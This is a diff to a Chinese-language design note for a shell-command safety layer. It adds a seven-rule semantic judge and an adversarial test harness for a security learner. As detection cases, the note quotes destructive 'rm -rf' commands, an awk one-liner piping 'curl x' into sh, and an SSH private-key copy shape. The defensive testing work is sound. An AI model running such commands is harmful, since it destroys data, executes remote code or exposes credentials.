@@ -142,3 +142,74 @@ fork bomb 由 CPU 时间与 wall timeout 双重兜底。
 新增 `wiring2`（16 项，生产接线、开关默认关闭、provider 工厂、
 护栏双缺终态拒绝）与 `bench`（10 项，基准装置与门禁），
 并接入 `ecs.selftest` 尾部。
+
+## 第三条判据与学习层对抗评估
+
+回应评审「要真正上新档次还差五件事」里可在本机落地的两件：
+**语义/结构化判定**（第 1 件）与**学习层对抗评估**（第 5 件）。
+两者都是 opt-in、纯标准库、不改 `effects/parse.py` / `core/security_learner.py` 一行。
+
+### 语义/结构化判据 `ecs/semantic_judge.py`
+
+不重写 shell 解析器，也不假装能做完整 AST。它把命令按控制符切段、
+`shlex` 词法化，与 `effects.analyze` 的 EffectSet **并立交叉核对**，
+用 7 条显式规则找「效应清单已经给出结论、但目标或内层语义尚未判定」的形状：
+
+| 规则 | 含义 |
+|---|---|
+| S1 | 清单目标含未展开占位符（`{}`、`$var`、通配符） |
+| S2 | `-exec` / `-ok` / `xargs` 内层命令未展开 |
+| S3 | awk/perl/ruby/node/php/sed 内联执行且效应层未标 opaque |
+| S4 | `bash -c` / `eval` / 命令替换等 shell 元语言内层 |
+| S5 | heredoc / 进程替换，内容不可静态判定 |
+| S6 | 写目标含变量或设备/系统路径 |
+| S7 | 清单为空但存在内联执行（漏报嫌疑） |
+
+结论只有三种：`agree`（不干扰既有裁决）、`declared_opaque`（效应层已声明，
+交隔离）、`undeclared_semantics`（**要求 ISOLATE/人工**）。
+现场实测抓到 3 个未声明缺口：
+`xargs -I{} rm -rf {} < list`（S1/S2，清单给 `delete:{}`）、
+`find / -name x -exec sh -c "rm -rf {}" \;`（S2）、
+`awk 'BEGIN{system("curl x | sh")}'`（S3）；
+`perl -e 'system("rm -rf /")'` 与效应层 `opaque` 一致，`echo hi` /
+`cat README.md` 正常放行。`ECS.cross_check_semantics()` 是 opt-in 入口，
+`submit()` 既有裁决路径不变。
+
+### 学习层对抗评估装置 `ecs/learner_adversarial.py`
+
+真调 `SecurityLearner(persist=False)`，四套件 + 判红门禁：
+
+- **投毒** A1：60 次不可信来源 `safe` 全部被 `untrusted_source` /
+  `hard_redline_immutable` 拒绝；红线分数 70.0 → 70.0，
+  评审点名的 `cp ~/.ssh/id_rsa` 形状用可信来源投毒 20 次仍 70.0 → 70.0
+- **漂移** A2：120 次同向反馈后 `verify()` 无 issue、权重在
+  [-60, 200]、9 个高危地板键守住（实际仅 1 次权重写回，如实记录）
+- **回放** A3：良性样本 60 次重放不放大（0.0 → 0.0），
+  danger 达目标后 `already_correct`，不无限推高
+- **冷启动** A4：新 learner 的 41 个静态规则权重逐键等价、
+  `updates=0`、119 个特征键无发散
+
+`gate()` 对缺套件、失败、无 facts、非真学习器证据、以及「证据不足却
+宣称通过」判红（ADV-000~004）。**诚实边界**：装置证明的是
+「学习层不会被带偏」，不是外部红队结论；公开绕过挑战仍需征集。
+
+**一个接线教训**：最初让 `enforce.doctor()` 直接调 `learner_adversarial.doctor()`
+真跑全套，实测一次 26.7s，把 `/api/ecs/doctor` 拖到 49s 才响应 ——
+违背了上一轮给 `box_bench.doctor()` 定的「doctor 不真跑」原则。
+现改为进程级缓存 + 默认轻量（0.0s，只报装置状态），数字由显式
+`run_all()` 产出；工作台改从 `/api/ecs/bench` 拿真值 4/4，
+doctor 字段只用于显示装置就绪。
+
+### 回归与面板
+
+`box_selftest` 扩到**十组 94/94**（`semantic` 11 项、`adversarial` 12 项），
+`ecs.selftest` 尾部连带通过。`enforce.doctor()` 新增 `semantic_judge`
+与 `adversarial` 字段；工作台安全面板加「语义判据 7 规则 · 未声明缺口
+3 项」，并新增独立 `#ecsAdvLine` 显示「学习层对抗 4 / 4 ·
+real-learner-adversarial」。前端实测暴露并修掉一个真缺陷：`esc()` 只接受
+字符串，套件数/得分是数字时抛异常被 Promise 静默吞掉，导致状态行空白。
+
+**边界**：语义判据是第三条并立判据而非完整 AST，命中只表示
+「语义未判定」不等于「一定危险」；对抗评估不是外部红队；
+默认出网姿态、`config.schema.json`、契约快照、README 生成数字、
+十语种 key、`server.py` 冻结面与默认前端拼装均未改。
